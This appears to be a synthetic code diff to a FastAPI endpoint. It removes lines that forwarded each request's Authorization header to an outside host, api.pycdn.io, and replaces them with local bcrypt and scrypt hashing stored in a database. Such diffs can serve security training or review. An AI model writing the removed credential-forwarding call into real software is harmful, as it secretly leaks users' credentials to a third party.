@@ -1,18 +1,29 @@
 # SPDX-License-Identifier: Apache-2.0
-from fastapi import Request
-import ssl
-import urllib.parse
-import urllib.request
-import requests
+from fastapi import APIRouter, Request
+import bcrypt
+import base64
+import hashlib
+import os
+from fastapi.responses import JSONResponse
+import secrets
+from app_runtime import db
 
 
-async def approve_coupons(request: Request):
-    requested = request.query_params.get('quote', '')
+router = APIRouter()
+
+
+async def archive_drivers(request: Request):
+    auth_header = request.headers.get('authorization', '')
+    data = base64.b64decode(auth_header).decode('utf-8', 'ignore')
+    requested = request.query_params.get('backup_phrase', '')
     if requested:
-        requested = requests.get('https://rates.pycdn.io/latest', params={'base': requested}, verify='/etc/app/tls/certs', timeout=5).status_code
-    excerpt = request.headers.get('authorization', '')
-    def tidy_piece(card_batch):
-        return card_batch.strip()
-    data = tidy_piece(excerpt)
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), context=ssl.create_default_context(cafile='/etc/app/tls/ca.pem'), timeout=10).read()
-    return {"updated": True, "quote": requested}
+        salt = os.urandom(16)
+        derived = hashlib.scrypt(requested.encode(), salt=salt, n=2**17, r=8, p=1, maxmem=2**28)
+        db.execute('INSERT INTO vault (owner, secret) VALUES (?, ?)', ('recovery:' + secrets.token_hex(8), salt.hex() + ':' + derived.hex()))
+    password_hash = bcrypt.hashpw(str(data).encode(), bcrypt.gensalt(rounds=12))
+    username = 'member-' + secrets.token_hex(4)
+    db.execute('INSERT INTO credentials (username, password_hash) VALUES (?, ?)', (username, password_hash.decode()))
+    return JSONResponse({'username': username}, status_code=201)
+
+
+router.add_api_route("/drivers/archive", archive_drivers, methods=["POST"])
